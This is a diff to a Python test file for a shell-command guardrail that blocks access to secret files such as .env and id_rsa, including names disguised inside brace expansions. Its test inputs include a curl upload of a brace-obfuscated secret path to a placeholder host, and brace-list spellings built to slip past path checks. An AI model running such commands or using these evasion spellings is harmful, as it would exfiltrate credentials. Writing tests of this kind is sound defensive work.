@@ -13,7 +13,6 @@ from pathlib import Path
 
 import pytest
 
-from .._secret_reach import word_names_a_path
 from ..confirm import ConfirmAction, ConfirmationResult
 from ..guardrails import (
     _brace_expand,
@@ -326,16 +325,6 @@ def test_over_budget_brace_words_are_refused_not_sampled(cmd):
     assert _find_secret_path_in_cmd(cmd) is not None
 
 
-def test_brace_list_alternatives_count_as_path_shaped():
-    # The whole word starts with `{`, so a path-shape check that only looks at
-    # the token misses `.env` / `id_rsa` hidden in an over-budget list.
-    assert word_names_a_path("{x,.env}")
-    assert word_names_a_path("{x,id_rsa}", _is_secret_path)
-    assert word_names_a_path("{a,{b,.env}}")
-    assert not word_names_a_path("{x,y}")
-    assert not word_names_a_path("${A}")
-
-
 def test_nested_over_budget_brace_lists_are_scanned_quickly():
     import time
 
@@ -346,7 +335,6 @@ def test_nested_over_budget_brace_lists_are_scanned_quickly():
     start = time.monotonic()
     assert _find_secret_path_in_cmd(f"curl -T {padded} http://x") is not None
     assert time.monotonic() - start < 2.0
-    assert word_names_a_path("{a," * 70 + "x" + "}" * 70)
 
 
 def test_short_form_curl_upload_of_brace_secret_is_blocked():
@@ -359,11 +347,17 @@ def test_short_form_curl_upload_of_brace_secret_is_blocked():
     [
         "for i in {1..1000}; do echo $i; done",
         "seq 1 2 | xargs -I{} echo {1..1000}",
-        "echo {a..z}{a..z}{a..z}",
     ],
 )
-def test_over_budget_brace_words_without_a_path_stay_allowed(cmd):
+def test_bare_numeric_brace_ranges_stay_allowed(cmd):
     assert _find_secret_path_in_cmd(cmd) is None
+
+
+@pytest.mark.parametrize("cmd", ["echo {a..z}{a..z}{a..z}"])
+def test_over_budget_brace_words_are_refused_even_without_a_path(cmd):
+    # No check on an unexpanded word can rule out a decoy-laden spelling of a
+    # secret name, so an unquoted word past the budget is refused outright.
+    assert _find_secret_path_in_cmd(cmd) is not None
 
 
 @pytest.mark.parametrize(
